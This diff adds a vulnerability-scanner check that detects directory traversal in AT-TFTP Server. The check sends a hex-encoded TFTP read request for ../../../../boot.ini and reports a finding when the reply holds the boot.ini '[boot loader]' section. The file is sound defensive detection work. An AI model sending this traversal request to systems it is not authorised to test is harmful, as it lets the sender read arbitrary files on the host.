@@ -1,0 +1,77 @@
+# AT-TFTP Server directory traversal — a TFTP read request whose file name climbs out of
+# the server's root with `../` sequences returns a file of the host (Windows boot.ini).
+#
+# Credit: detection target adapted from Greenbone's AT-TFTP directory traversal check
+# (GPL-2.0-only).
+#
+# Improvements over the source check:
+#   - a control read of a random absent file runs first; a server that answers every read
+#     with a data packet is not reported;
+#   - the reply must be a TFTP DATA packet (opcode 3) whose payload carries the boot.ini
+#     "[boot loader]" section, not a bare substring match on the datagram.
+# The request only reads; the file content is never copied into the finding.
+uid: 4b8d21f6-3c0e-4a57-9d7a-6e1f8a52c9b3
+name: "AT-TFTP Server directory traversal"
+description: |
+  Tests a TFTP server for directory traversal. The feed first sends a read request for a
+  random file name that cannot exist and requires an error reply (a server that answers
+  every read with data is not reported). It then sends a read request for
+  ../../../../boot.ini in netascii mode over UDP. A DATA reply whose payload holds the
+  "[boot loader]" section of boot.ini proves the server resolves the file outside its root,
+  so any client can read arbitrary files of the host. The request only reads; the file
+  content is not stored in the finding.
+category: file-read
+cves: []
+severity: medium
+cvss: 5.8
+confidence_base: 0.30
+tags: [tftp, udp, directory-traversal, file-read, windows]
+services: [tftp]
+ports: [69]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://www.rfc-editor.org/rfc/rfc1350"
+
+steps:
+  - id: init
+    action: set_var
+    var_name: ctl
+    var_value: false
+
+  - id: ctl-req
+    action: script
+    store_as: creq
+    code: |
+      #{ h: "0001" + hexstr("noctis-" + rand_str(10) + ".txt") + "00" + hexstr("netascii") + "00" }
+
+  - id: control
+    action: udp_probe
+    port: "{{port}}"
+    timeout_secs: 3
+    send_hex: "{{creq.h}}"
+    store_as: ctl
+
+  # a control answered with DATA means the server serves any name: no traversal read
+  - id: traverse
+    action: udp_probe
+    condition: "!(type_of(ctl) == \"map\" && ctl.responded == true && type_of(ctl.response_hex) == \"string\" && substr(ctl.response_hex, 0, 3) == \"0003\")"
+    port: "{{port}}"
+    timeout_secs: 3
+    send_hex: "00012e2e2f2e2e2f2e2e2f2e2e2f626f6f742e696e69006e6574617363696900"
+    store_as: trav
+
+  - id: report
+    action: match
+    condition: "type_of(trav) == \"map\" && trav.responded == true && type_of(trav.response_hex) == \"string\" && substr(trav.response_hex, 0, 3) == \"0003\" && stridx(tolower(trav.response_hex), \"5b626f6f74206c6f616465725d\") >= 4"
+    source: trav.response_hex
+    pattern: "^0003"
+    on_match:
+      finding:
+        title: "AT-TFTP Server directory traversal"
+        description: "A TFTP read request for ../../../../boot.ini returned a DATA packet carrying the [boot loader] section, so the server resolves file names outside its root directory."
+        remediation: "Update the TFTP server to a release that rejects path traversal, run it with a chroot-style root, and restrict UDP/69 to trusted hosts."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "TFTP RRQ ../../../../boot.ini (netascii) answered with a DATA packet containing the boot.ini [boot loader] section; the content is not recorded."
+      stop: true
